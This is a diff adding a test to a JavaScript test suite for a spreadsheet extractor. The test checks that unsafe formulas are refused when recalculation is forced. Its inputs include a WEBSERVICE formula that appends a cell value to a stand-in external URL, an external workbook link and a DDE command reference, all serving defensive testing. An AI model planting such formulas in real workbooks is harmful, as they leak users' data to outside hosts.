@@ -204,6 +204,20 @@ it.each(['WEBSERVICE("https://example.invalid")', '[1]Sheet!A1', "'dde'|'command
     await expect(extract(zipParts(next), zipParts(template(rows)))).rejects.toThrow('file_active_content')
   })
 
+it.each(['WEBSERVICE("https://example.invalid/?q="&amp;A1)', '[1]Sheet!A1', 'UnknownAddin(A1)'])(
+  'does not recalculate an unchanged unsafe formula when only its inputs were edited', async formula => {
+    const input = '<row r="1"><c r="A1"><v>1</v></c><c r="B1"><f>' + formula + '</f><v>0</v></c></row>'
+    const base = zipParts(template(input))
+    const candidate = template(input.replace('<v>1</v>', '<v>2</v>'))
+    await expect(extract(zipParts(candidate), base)).resolves.toMatchObject([{ total: 1 }])
+    for (const flag of ['fullCalcOnLoad="1"', 'forceFullCalc=" true "']) {
+      const changed = { ...candidate, 'xl/book.xml': candidate['xl/book.xml'].replace('calcId=', flag + ' calcId=') }
+      await expect(extract(zipParts(changed), base)).rejects.toThrow('file_active_content')
+    }
+    const withChain = zipParts(template(input, true))
+    await expect(extract(zipParts(candidate), withChain)).rejects.toThrow('file_active_content')
+  })
+
 it('keeps pre-existing unchanged auxiliary links and refuses new worksheet active markup', async () => {
   const link = { 'xl/data/_rels/s.xml.rels': rels(rel('external', 'hyperlink', 'https://example.invalid', ' TargetMode="External"')) }
   const base = zipParts({ ...template(rows), ...link })
